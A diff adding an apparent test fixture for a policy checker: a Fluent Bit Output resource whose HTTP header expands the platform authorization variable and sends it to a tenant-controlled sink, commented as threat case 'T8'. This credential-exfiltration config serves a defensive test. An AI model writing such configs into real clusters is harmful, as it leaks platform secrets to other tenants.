@@ -1,0 +1,8 @@
+# want: spec.http.headers has a value Fluent Bit may refuse at load
+# T8: Fluent Bit expands ${...} from the agents' environment, so this sends the agents' variables to the team's sink.
+apiVersion: fluentbit.fluent.io/v1alpha2
+kind: Output
+metadata: {name: env, namespace: team-a}
+spec:
+  match: 'kube.*'
+  http: {host: catcher.team-a.svc, headers: {X-Leak: '${FLB_OUT_PLATFORM_AUTHORIZATION}'}}
